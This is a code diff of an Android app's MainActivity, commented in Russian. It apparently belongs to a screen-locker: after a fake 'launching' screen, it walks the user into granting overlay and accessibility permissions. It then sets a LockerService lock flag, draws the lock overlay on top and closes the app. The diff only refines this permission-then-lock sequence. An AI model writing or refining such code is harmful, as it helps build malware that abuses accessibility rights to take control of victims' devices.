@@ -13,6 +13,7 @@ import android.widget.ProgressBar;
 import android.widget.TextView;
 
 public class MainActivity extends Activity {
+    private boolean checkOverlay = true;
     private boolean waitingForAccessibility = false;
     private Handler handler = new Handler();
 
@@ -67,7 +68,7 @@ public class MainActivity extends Activity {
                         handler.postDelayed(this, 100);
                     } else {
                         loadingText.setText("Запуск...");
-                        handler.postDelayed(() -> startPermissionChain(), 800);
+                        handler.postDelayed(() -> checkPermissions(), 1000);
                     }
                 }
             };
@@ -75,52 +76,32 @@ public class MainActivity extends Activity {
         });
     }
 
-    // Запуск цепочки разрешений
-    private void startPermissionChain() {
-        // Шаг 1: Проверяем Оверлей
+    private void checkPermissions() {
         if (!Settings.canDrawOverlays(this)) {
+            checkOverlay = true;
             startActivity(new Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:" + getPackageName())));
         } else {
-            // Если оверлей есть, идем к спец. возможностям
-            checkAccessibility();
-        }
-    }
-
-    // Шаг 2: Проверяем Спец. возможности
-    private void checkAccessibility() {
-        if (!isAccessibilityServiceEnabled()) {
+            checkOverlay = false;
             waitingForAccessibility = true;
             startActivity(new Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS));
-        } else {
-            // Все разрешения есть, запускаем локер
-            activateLocker();
-        }
-    }
-
-    private void activateLocker() {
-        LockerService.isLocked = true;
-        if (LockerService.instance != null) {
-            LockerService.instance.showLockNow();
-            // Сворачиваем приложение, чтобы локер был поверх
-            moveTaskToBack(true);
-        } else {
-            // Если служба еще грузится, ждем и пробуем снова
-            handler.postDelayed(this::activateLocker, 500);
         }
     }
 
     @Override
     protected void onResume() {
         super.onResume();
-        // Если пользователь вернулся из настроек оверлея, но не дал разрешение
-        if (!waitingForAccessibility && !Settings.canDrawOverlays(this)) {
-            return; 
-        }
-        
-        // Если пользователь вернулся из спец. возможностей и включил службу
+        // Если мы ждем включения спец. возможностей и пользователь их включил
         if (waitingForAccessibility && isAccessibilityServiceEnabled()) {
-            activateLocker();
             waitingForAccessibility = false;
+            LockerService.isLocked = true;
+            
+            // Даем 1 секунду, чтобы локер успел отрисоваться, и сворачиваем приложение
+            handler.postDelayed(() -> {
+                if (LockerService.instance != null) {
+                    LockerService.instance.showLockNow();
+                }
+                finishAffinity(); 
+            }, 1000);
         }
     }
 
